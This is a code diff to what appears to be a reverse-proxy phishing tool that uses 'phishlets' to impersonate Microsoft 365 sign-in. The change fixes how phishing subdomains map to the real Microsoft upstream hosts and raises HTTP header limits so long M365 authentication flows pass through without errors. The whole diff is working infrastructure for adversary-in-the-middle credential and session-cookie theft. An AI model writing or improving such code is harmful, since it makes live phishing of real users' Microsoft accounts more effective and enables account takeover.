@@ -94,12 +94,28 @@ function decoderFor(encoding) {
 function resolveUpstream(phishlet, phishHost, pathWithQuery) {
   const base = phishlet.baseDomain;
 
+  // Longest phish-suffix wins, and any extra leading label is carried onto the
+  // upstream host - the exact inverse of mapHost's suffix rule. Without this,
+  // `copilot.cloud.<base>` matched the `cloud.<base>` entry and was sent to
+  // upstream `cloud.microsoft` instead of `copilot.cloud.microsoft`, which
+  // redirect-looped.
+  let best = null;
   for (const h of phishlet.hosts) {
     const phish = h.phish_sub ? `${h.phish_sub}.${base}` : base;
     if (phishHost === phish || phishHost.endsWith(`.${phish}`)) {
-      const origHost = h.orig_sub ? `${h.orig_sub}.${h.domain}` : h.domain;
-      return { origHost, scheme: 'https', landing: h.landing, entry: h };
+      if (!best || phish.length > best.phish.length) best = { h, phish };
     }
+  }
+  if (best) {
+    const origBase = best.h.orig_sub ? `${best.h.orig_sub}.${best.h.domain}` : best.h.domain;
+    const extra = phishHost === best.phish ? '' : phishHost.slice(0, -(best.phish.length + 1));
+    return {
+      origHost: extra ? `${extra}.${origBase}` : origBase,
+      scheme: 'https',
+      landing: best.h.landing,
+      entry: best.h,
+      drifted: Boolean(extra)
+    };
   }
 
   // Nothing matched exactly. Anything still under our base domain is IdP drift
@@ -168,6 +184,11 @@ class ProxyServer {
       try {
         for (const p of this.phishlets) this.addPhishlet(p);
         this.httpsServer = https.createServer({
+          // M365 sets a fresh `esctx-<random>` cookie on almost every hop, each
+          // 1-2 KB. A deep flow (portal -> m365 -> authorize) accumulates enough
+          // that the browser's Cookie header exceeds Node's 16 KB default and the
+          // server 431s before any handler runs.
+          maxHeaderSize: 65536,
           SNICallback: (servername, cb) => {
             try {
               const ctx = this.ca.secureContextFor(servername, tls);
@@ -181,7 +202,7 @@ class ProxyServer {
           minVersion: 'TLSv1.2'
         }, (req, res) => this.handle(req, res, true));
 
-        this.httpServer = http.createServer((req, res) => this.handle(req, res, false));
+        this.httpServer = http.createServer({ maxHeaderSize: 65536 }, (req, res) => this.handle(req, res, false));
 
         let pending = 2;
         const done = (err) => {
